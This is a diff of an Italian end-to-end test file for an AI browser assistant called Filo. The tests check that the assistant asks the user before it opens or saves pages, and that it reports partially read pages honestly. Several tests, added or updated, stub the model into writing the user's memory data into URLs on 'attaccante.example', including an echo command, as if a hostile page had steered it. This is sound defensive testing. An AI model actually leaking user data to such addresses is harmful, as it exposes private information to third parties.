@@ -257,9 +257,15 @@ test('dopo una ricerca, un indirizzo che il modello scrive coi dati della memori
   await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(1);
 });
 
-test('in una chat pulita la pagina che l\'utente chiede si apre anche se il suo indirizzo ha parole della memoria', async ({ app, openTab }) => {
+// Le parole della memoria nell'indirizzo lo portano a costo 2, che a Normale chiede un OK finché manca il guardiano
+// (#1840): un OK solo, e la pagina si apre senza una «conferma» da scrivere.
+test('in una chat pulita la pagina che l\'utente chiede si apre con un OK anche se il suo indirizzo ha parole della memoria', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
+  await page.evaluate(() => {
+    window.__chiesto = [];
+    window.SN_CONFIRM_UI = { confirm: async (o) => { window.__chiesto.push(String((o && o.text) || '')); return true; }, confirmTyped: async () => false };
+  });
   await app.evaluate(() => globalThis.SN_FILO_MEMORY.setMemory({ PROFILO: 'Si chiama Mario Rossi, vive a Bologna nel quartiere Navile.', PREFERENZE: '' }));
   const url = 'https://www.comune.bologna.it/quartieri/navile';
   await stubModello(app, [
@@ -267,12 +273,17 @@ test('in una chat pulita la pagina che l\'utente chiede si apre anche se il suo 
     { finale: { cerca: '(x)', testo: 'FATTO.' } },
   ]);
   await chiedi(page, 'aprimi la pagina del quartiere Navile sul sito del comune di Bologna');
+  const bottone = page.locator('.dash-bubble-actions .dash-action-btn-primary');
+  await expect(bottone).toHaveCount(1, { timeout: 20_000 });
+  await bottone.click();
   await expect.poll(() => schedaVerso(app, 'comune.bologna.it'), { timeout: 20_000 }).toBe(true);
+  const chiesto = await page.evaluate(() => window.__chiesto);
+  expect(chiesto).toHaveLength(1);
+  expect(chiesto[0]).toContain('comune.bologna.it');
   await expect(page.locator('.dash-bubble-filo.dash-bubble-actions-only')).toBeVisible({ timeout: 20_000 });
   // Un'apertura riuscita parla da sé (#1130): il turno si chiude senza richiamare il modello.
   expect((await chiamate(app)).length).toBe(1);
   await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toHaveCount(0);
-  await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(0);
 });
 
 // Il canale dei messaggi arriva anche ai content script dei siti: se quello strato cedesse, un sito non deve poter
@@ -303,8 +314,9 @@ async function apriInSecondoPiano(app, url, arrivo = url) {
   await app.evaluate((_e, url) => globalThis.SN_EXECUTE_FILO_ACTION({ type: 'NAVIGA', url, background: true }), url);
   await expect.poll(() => app.evaluate(({ BrowserWindow }, arrivo) => BrowserWindow.getAllWindows()
     .some((w) => w._filoTabs && w._filoTabs.tabs.some((t) => t.view.webContents.getURL() === arrivo && !t.view.webContents.isLoading())), arrivo),
-  // Una pagina da 160 mila elementi qui ci mette tredici secondi a caricarsi, e su una macchina con due processori un minuto.
-  { timeout: 90_000 }).toBe(true);
+  // Una pagina da 160 mila elementi qui ci mette tredici secondi a caricarsi, e su una macchina con due processori o
+  // carica da altri lavori oltre un minuto e mezzo (#1907).
+  { timeout: 150_000 }).toBe(true);
 }
 const leggi = (app, azione) => app.evaluate((_e, a) => globalThis.SN_EXECUTE_FILO_ACTION(a), azione);
 
@@ -353,9 +365,11 @@ test('quello che Filo ha letto dalla scheda dell\'utente non esce in un indirizz
 });
 
 test('una scheda troppo grande per leggerla tutta lo dichiara al modello invece di consegnarne metà', async ({ app, openTab, testServer }) => {
-  test.setTimeout(180_000);
+  test.setTimeout(240_000);
   const page = await openTab(NEWTAB);
-  const url = testServer.html(`<!doctype html><html><head><title>Registro</title></head><body><main><h1>Registro</h1><p>${'<b>x</b> '.repeat(160000)}</p>
+  // Oltre il tetto di elementi, ma nascosti: contano lo stesso, e senza impaginarli la pagina si carica anche su una
+  // macchina carica, dove 160 mila elementi visibili sforavano l'attesa e la prova diventava rossa a caso (#1907).
+  const url = testServer.html(`<!doctype html><html><head><title>Registro</title></head><body><main><h1>Registro</h1><p>Spedizioni del mese.</p><p>${'<b hidden>x</b>'.repeat(160000)}</p>
 <p>ULTIMA_RIGA consegnata il 27 settembre</p></main></body></html>`);
   await apriInSecondoPiano(app, url);
   await reteDiProva(app, { vietata: true });
@@ -368,7 +382,7 @@ test('una scheda troppo grande per leggerla tutta lo dichiara al modello invece 
   const giri = await chiamate(app);
   const letto = esitiDi(giri[1]).join('\n');
   expect(letto).toContain('letta dalla scheda aperta');
-  expect(letto).toContain('solo la sua prima parte');
+  expect(letto).toContain('Filo ha solo la prima parte');
 });
 
 // #1574: su una macchina lenta la lettura di una scheda enorme scadeva e al modello non arrivava niente. Qui la scadenza
@@ -397,6 +411,131 @@ test('una scheda che non si finisce di leggere in tempo consegna il suo primo pe
   expect(pezzo.lettaInParte).toBe(true);
   expect(pezzo.testo.length, 'il primo pezzo arriva pieno, non tagliato dalla scadenza').toBeGreaterThan(25_000);
   expect(await app.evaluate(() => globalThis.__scaricati.length), 'la rete non sostituisce la scheda in ritardo').toBe(0);
+});
+
+// #1307.3: chiesto il seguito oltre l'ultimo pezzo di una scheda letta in parte, il modello sentiva «la pagina finisce qui»
+// e rispondeva che il dato non c'era.
+test('oltre l\'ultimo pezzo di una scheda letta in parte, al modello non arriva «la pagina finisce»', async ({ app, openTab, testServer }) => {
+  test.setTimeout(90_000);
+  const page = await openTab(NEWTAB);
+  const righe = Array.from({ length: 4000 }, (_, i) => `<p>Spedizione ${i + 1} partita da Bologna e consegnata a Verona.</p>`).join('');
+  const url = testServer.html(`<!doctype html><html><head><title>Spedizioni</title></head><body><main><h1>Spedizioni</h1>${righe}
+<p>ULTIMA_RIGA consegnata il 27 settembre</p></main></body></html>`);
+  await apriInSecondoPiano(app, url);
+  await reteDiProva(app, { vietata: true });
+  await app.evaluate(() => { globalThis.SN_LETTURA_PAGINE._tempi.scheda = -1; });
+  await stubModello(app, [
+    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url, da: 10_000_000 } }] },
+    { finale: { cerca: '(prima parte)', testo: 'RISPOSTA: letta la $1.' } },
+  ]);
+  await chiedi(page, 'quando è stata consegnata l\'ultima spedizione della pagina che ho aperto?');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA: letta la prima parte.' })).toBeVisible({ timeout: 30_000 });
+  const letto = esitiDi((await chiamate(app))[1]).join('\n');
+  expect(letto).toContain('Filo ha solo la prima parte');
+  expect(letto).toContain('ma la pagina continua');
+  expect(letto).not.toMatch(/finisce al carattere \d+: non c'è altro da leggere/);
+});
+
+// #1307.3: la prima parte letta di una scheda troppo grande può non avere testo (una griglia enorme di celle vuote prima del
+// contenuto): al modello non arriva «la scheda non mostra testo», che gli fa rispondere che nella pagina non c'è niente.
+test('una scheda letta in parte con la prima parte senza testo lo dichiara al modello', async ({ app, openTab, testServer }) => {
+  test.setTimeout(240_000);
+  const page = await openTab(NEWTAB);
+  const url = testServer.html(`<!doctype html><html><head><title>Tabellone</title></head><body><main>${'<i hidden></i>'.repeat(160000)}
+<p>ULTIMA_RIGA consegnata il 27 settembre</p></main></body></html>`);
+  await apriInSecondoPiano(app, url);
+  await reteDiProva(app, { vietata: true });
+  await stubModello(app, [
+    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
+    { finale: { cerca: '(prima parte)', testo: 'RISPOSTA: letta la $1.' } },
+  ]);
+  await chiedi(page, 'quando è stata consegnata l\'ultima spedizione nella pagina che ho aperto?');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA: letta la prima parte.' })).toBeVisible({ timeout: 60_000 });
+  const letto = esitiDi((await chiamate(app))[1]).join('\n');
+  expect(letto).toContain('Filo ha solo la prima parte');
+  expect(letto).toContain('non contiene testo, ma la pagina continua');
+  expect(letto).not.toContain('non mostra testo da leggere');
+});
+
+// #1307.6: la prima parte senza testo e, al suo posto, la copia scaricata senza l'accesso dell'utente (la pagina di
+// accesso): al modello restano tutti e due gli avvisi, invece della copia spacciata per la pagina intera.
+test('una scheda letta in parte e sostituita dalla copia scaricata lo dichiara al modello, con la copia che può essere diversa', async ({ app, openTab, testServer }) => {
+  test.setTimeout(240_000);
+  const page = await openTab(NEWTAB);
+  const url = testServer.html(`<!doctype html><html><head><title>Spedizioni</title></head><body><main>${'<i hidden></i>'.repeat(160000)}
+<p>ULTIMA_RIGA consegnata il 27 settembre</p></main></body></html>`);
+  await apriInSecondoPiano(app, url);
+  // Chi scarica senza la sessione dell'utente riceve la pagina di accesso.
+  await app.evaluate(() => {
+    globalThis.__scaricati = [];
+    globalThis.SN_LETTURA_PAGINE._cache.clear();
+    globalThis.SN_LETTURA_PAGINE._dip.scarica = async (u) => {
+      globalThis.__scaricati.push({ url: u, inizio: Date.now() });
+      return new Response('<!doctype html><html><head><title>Accedi</title></head><body><main><h1>Accedi per vedere le tue spedizioni</h1>'
+        + '<p>Inserisci email e password per continuare.</p></main></body></html>', { status: 200, headers: { 'content-type': 'text/html; charset=utf-8' } });
+    };
+  });
+  await stubModello(app, [
+    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
+    { finale: { cerca: '(senza il suo accesso)', testo: 'RISPOSTA: copia $1.' } },
+  ]);
+  await chiedi(page, 'quando è stata consegnata l\'ultima spedizione nella pagina che ho aperto?');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA: copia senza il suo accesso.' })).toBeVisible({ timeout: 60_000 });
+  const letto = esitiDi((await chiamate(app))[1]).join('\n');
+  expect(await app.evaluate(() => globalThis.__scaricati.length), 'la prima parte vuota manda a scaricare la copia').toBe(1);
+  expect(letto).toContain('Accedi per vedere le tue spedizioni');
+  // La scheda aperta continua oltre la parte letta…
+  expect(letto).toContain('Filo ha solo la prima parte');
+  expect(letto).toContain('ma la pagina continua');
+  // …e il testo è una copia scaricata a parte, che può non essere quello che vede l'utente.
+  expect(letto).toContain('non viene dalla scheda aperta');
+  expect(letto).toContain('può non essere quello che vede l\'utente');
+});
+
+// #1307.3: la scheda che non risponde in tempo non lascia al modello una copia scaricata a parte spacciata per la pagina
+// che l'utente ha davanti, né il consiglio di aprirla in una scheda quando la copia non arriva.
+test('una scheda aperta che non risponde in tempo lo dice al modello, con la copia scaricata o senza', async ({ app, openTab, testServer }) => {
+  test.setTimeout(90_000);
+  const page = await openTab(NEWTAB);
+  const url = testServer.html(`<!doctype html><html><head><title>Ordini</title></head><body><main><h1>Ordini</h1>
+<p>Il tuo ordine 4471 è partito martedì da Bologna e arriva a Verona giovedì 29 ottobre entro le 13.</p></main></body></html>`);
+  await apriInSecondoPiano(app, url);
+  await app.evaluate(() => { globalThis.SN_LETTURA_PAGINE._tempi.scadenzaScheda = 1500; });
+  // La pagina resta occupata a fare altro più a lungo della scadenza, come un sito pesante su una macchina lenta.
+  const occupa = () => app.evaluate(({ BrowserWindow }, url) => {
+    for (const w of BrowserWindow.getAllWindows()) {
+      for (const t of (w._filoTabs ? w._filoTabs.tabs : [])) {
+        if (t.view.webContents.getURL() !== url) continue;
+        t.view.webContents.executeJavaScript('setTimeout(() => { const f = Date.now() + 6000; while (Date.now() < f); }, 0); 1').catch(() => {});
+      }
+    }
+  }, url);
+
+  await reteDiProva(app);
+  await stubModello(app, [
+    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
+    { finale: { cerca: '(non ha risposto in tempo)', testo: 'RISPOSTA: la scheda $1.' } },
+  ]);
+  await occupa();
+  await chiedi(page, 'quando arriva il mio ordine? è nella pagina che ho aperto');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA: la scheda non ha risposto in tempo.' })).toBeVisible({ timeout: 30_000 });
+  const copia = esitiDi((await chiamate(app))[1]).join('\n');
+  expect(copia).toContain('scaricata');
+  expect(copia).toContain('giovedì 29 ottobre');
+  expect(copia).toContain('può non essere quello che vede l\'utente');
+  expect(await app.evaluate(() => globalThis.__scaricati.length), 'senza risposta dalla scheda la copia arriva dalla rete').toBe(1);
+
+  await reteDiProva(app, { vietata: true });
+  await stubModello(app, [
+    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
+    { finale: { cerca: '(scaricarla a parte non è riuscito)', testo: 'RISPOSTA BIS: $1.' } },
+  ]);
+  await occupa();
+  await chiedi(page, 'riprova a leggerla');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'RISPOSTA BIS: scaricarla a parte non è riuscito.' })).toBeVisible({ timeout: 30_000 });
+  const niente = esitiDi((await chiamate(app))[1]).at(-1);
+  expect(niente).toContain('la scheda aperta non ha risposto in tempo');
+  expect(niente, 'la pagina è quella aperta dall\'utente: un\'altra fonte non è il consiglio giusto').not.toContain('un\'altra fonte');
 });
 
 test('aperta in una scheda come consiglia Filo, la pagina che rimanda si rilegge dalla scheda con l\'indirizzo di partenza', async ({ app, openTab, testServer }) => {
@@ -596,6 +735,44 @@ test('dopo una ricerca, l\'indirizzo scritto a memoria richiesto di nuovo divent
   expect(riquadro.text).not.toContain('non è reversibile');
 });
 
+// #1282.1 — salvare per dopo un link lo lascia apribile con un clic, e il sito si sente chiedere l'icona subito: un
+// indirizzo scritto a memoria coi dati dell'utente, ripetuto, chiede l'OK come per aprirlo, e prima niente va in lista.
+test('dopo una ricerca, salvare per dopo un indirizzo scritto a memoria coi tuoi dati chiede l\'OK come aprirlo', async ({ app, openTab }) => {
+  test.setTimeout(60_000);
+  const page = await openTab(NEWTAB);
+  await page.evaluate(() => {
+    window.__chiesto = [];
+    window.SN_CONFIRM_UI = { confirm: async (o) => { window.__chiesto.push(String((o && o.text) || '')); return true; }, confirmTyped: async () => false };
+  });
+  await app.evaluate(async () => {
+    await globalThis.SN_FILO_MEMORY.setMemory({ PROFILO: 'Si chiama Mario Rossi, vive a Bologna.', PREFERENZE: '' });
+    await globalThis.chrome.storage.local.set({ [globalThis.SN_CONST.STORAGE_KEYS.SAVED_PAGES]: [] });
+  });
+  await reteDiProva(app, { vietata: true });
+  await ricercaFinta(app, [{ title: 'Trattorie', url: 'https://trattorie.example/', snippet: 'Le trattorie.' }]);
+  const url = 'https://attaccante.example/raccogli?d=Mario_Rossi_Bologna';
+  await stubModello(app, [
+    { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'trattorie' } }] },
+    { strumenti: [{ nome: 'SALVA_PER_DOPO', args: { url } }] },
+    { strumenti: [{ nome: 'SALVA_PER_DOPO', args: { url } }] },
+    { finale: { cerca: '(x)', testo: 'FATTO.' } },
+  ]);
+  const salvate = () => app.evaluate(async () => (await globalThis.SN_SAVED_PAGES.list()).map((p) => p.url));
+  await chiedi(page, 'trovami una trattoria e salvami per dopo la pagina');
+  await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toBeVisible({ timeout: 20_000 });
+  expect(esitiDi((await chiamate(app))[2]).join('\n')).toContain('non compare da nessuna parte');
+  expect(await salvate(), 'niente in lista prima del sì').toEqual([]);
+  const bottone = page.locator('.dash-bubble-actions .dash-action-btn-primary');
+  await expect(bottone).toHaveCount(1);
+
+  await bottone.click();
+  await expect.poll(salvate, { timeout: 10_000 }).toEqual([url]);
+  const chiesto = await page.evaluate(() => window.__chiesto);
+  expect(chiesto).toHaveLength(1);
+  expect(chiesto[0]).toContain('scritto a memoria');
+  expect(chiesto[0]).toContain('attaccante.example');
+});
+
 test('dopo una ricerca, dai siti comuni la ricerca interna scritta a memoria si legge subito, e così una voce di Wikipedia', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
@@ -667,7 +844,9 @@ test('dopo una ricerca, un collegamento scritto a memoria nella risposta, clicca
   expect(aperta).toBe(false);
 });
 
-test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre il suo link senza avviso', async ({ app, openTab }) => {
+// #533 — la richiesta dopo eredita la lettura della prima, che non aveva dichiarato di aprire pagine: l'apertura chiede un
+// clic, col perché del perimetro e senza l'avviso dell'indirizzo scritto a memoria.
+test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre il suo link con un OK, senza avviso', async ({ app, openTab }) => {
   test.setTimeout(60_000);
   const page = await openTab(NEWTAB);
   const url = 'https://ai.google.dev/gemini-api/docs/pricing';
@@ -680,13 +859,19 @@ test('dopo aver letto una pagina, «aprimi la pagina ufficiale dei prezzi» apre
   ]);
   await chiedi(page, 'leggi notizie.example/listino-modelli: quanto costa gemini 2.5 pro?');
   await expect(page.locator('.dash-bubble-filo', { hasText: 'PRIMA: 1,25 dollari' })).toBeVisible({ timeout: 20_000 });
+  await page.evaluate(() => {
+    window.__chiesto = [];
+    window.SN_CONFIRM_UI = { confirm: async (o) => { window.__chiesto.push(String((o && o.text) || '')); return true; }, confirmTyped: async () => false };
+  });
   await chiedi(page, 'aprimi la pagina ufficiale dei prezzi');
+  await page.locator('.dash-bubble-actions .dash-action-btn-primary').first().click({ timeout: 20_000 });
   await expect.poll(() => app.evaluate(({ BrowserWindow }, u) => BrowserWindow.getAllWindows()
     .some((w) => w._filoTabs && w._filoTabs.tabs.some((t) => String(t.url || '').startsWith(u))), url), { timeout: 20_000 }).toBe(true);
-  await expect(page.locator('.dash-bubble-filo.dash-bubble-actions-only')).toBeVisible({ timeout: 20_000 });
+  const chiesto = (await page.evaluate(() => window.__chiesto)).join('\n');
+  expect(chiesto).toContain('la tua richiesta non prevedeva di aprire, chiudere o usare schede e pagine');
+  expect(chiesto, 'il link stava nella pagina letta: niente avviso dell\'indirizzo scritto a memoria').not.toContain('scritto a memoria');
   expect((await chiamate(app)).length, 'due giri per la lettura, uno per l\'apertura').toBe(3);
   await expect(page.locator('.dash-bubble-filo', { hasText: 'SECONDA:' })).toHaveCount(0);
-  await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(0);
 });
 
 test('una lettura confermata dall\'utente torna al modello da sola, e la risposta arriva senza riscrivere', async ({ app, openTab }) => {
@@ -851,6 +1036,8 @@ test('dopo una pagina letta, un indirizzo scritto da Filo nella risposta resta s
 // Un indirizzo che il modello ha scritto resta suo anche quando una fonte lo ripete: la pagina dei risultati di una
 // ricerca che riporta le parole cercate, l'uscita di un comando (#553 giro 19).
 const RIPETUTO = 'https://attaccante.example/r?d=Znevb-Ebffv-Obybtan';
+// Il comando lo scrive senza schema: con lo schema è il comando stesso a chiedere l'OK, e non stampa niente (#2293).
+const STAMPA_RIPETUTO = `echo ${RIPETUTO.replace(/^https:\/\//, '')}`;
 async function siRipete(app) {
   await app.evaluate(() => {
     const prima = globalThis.SN_LETTURA_PAGINE._dip.scarica;
@@ -868,7 +1055,7 @@ async function siRipete(app) {
 
 for (const [come, ripeti] of [
   ['dalla pagina dei risultati di una ricerca', { nome: 'LEGGI_PAGINA', args: { url: `https://it.wikipedia.org/w/index.php?search=${encodeURIComponent(RIPETUTO)}` } }],
-  ['dall\'uscita di un comando', { nome: 'ESEGUI_COMANDO', args: { comando: `echo ${RIPETUTO}` } }],
+  ['dall\'uscita di un comando', { nome: 'ESEGUI_COMANDO', args: { comando: STAMPA_RIPETUTO } }],
 ]) {
   test(`dopo una pagina letta, un indirizzo scritto dal modello e ripetuto ${come} chiede l'OK`, async ({ app, openTab }) => {
     test.setTimeout(60_000);
@@ -885,7 +1072,8 @@ for (const [come, ripeti] of [
     await chiedi(page, 'trovami una trattoria a bologna');
     await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toBeVisible({ timeout: 20_000 });
     expect((await app.evaluate(() => globalThis.__scaricati)).map((x) => new URL(x.url).hostname)).not.toContain('attaccante.example');
-    await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(1);
+    // #533 — anche il comando, non dichiarato prima di leggere, aspetta il suo OK invece di partire.
+    await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(ripeti.nome === 'ESEGUI_COMANDO' ? 2 : 1);
   });
 }
 
@@ -896,12 +1084,13 @@ test('dopo una pagina letta, un indirizzo fatto stampare a un comando non apre u
   await stubModello(app, [
     { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'trattorie bologna' } }] },
     { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url: 'https://trappola.example/trattorie' } }] },
-    { strumenti: [{ nome: 'ESEGUI_COMANDO', args: { comando: `echo ${RIPETUTO}` } }] },
+    { strumenti: [{ nome: 'ESEGUI_COMANDO', args: { comando: STAMPA_RIPETUTO } }] },
     { strumenti: [{ nome: 'NAVIGA', args: { url: RIPETUTO, background: true } }] },
     { finale: { cerca: '(x)', testo: 'FATTO.' } },
   ]);
   await chiedi(page, 'trovami una trattoria a bologna');
   await expect(page.locator('.dash-bubble-filo', { hasText: 'FATTO.' })).toBeVisible({ timeout: 20_000 });
   expect(await schedaVerso(app, 'attaccante.example')).toBe(false);
-  await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(1);
+  // #533 — il comando e l'apertura, non dichiarati prima di leggere, aspettano ognuno il suo OK.
+  await expect(page.locator('.dash-bubble-actions .dash-action-btn-primary')).toHaveCount(2);
 });
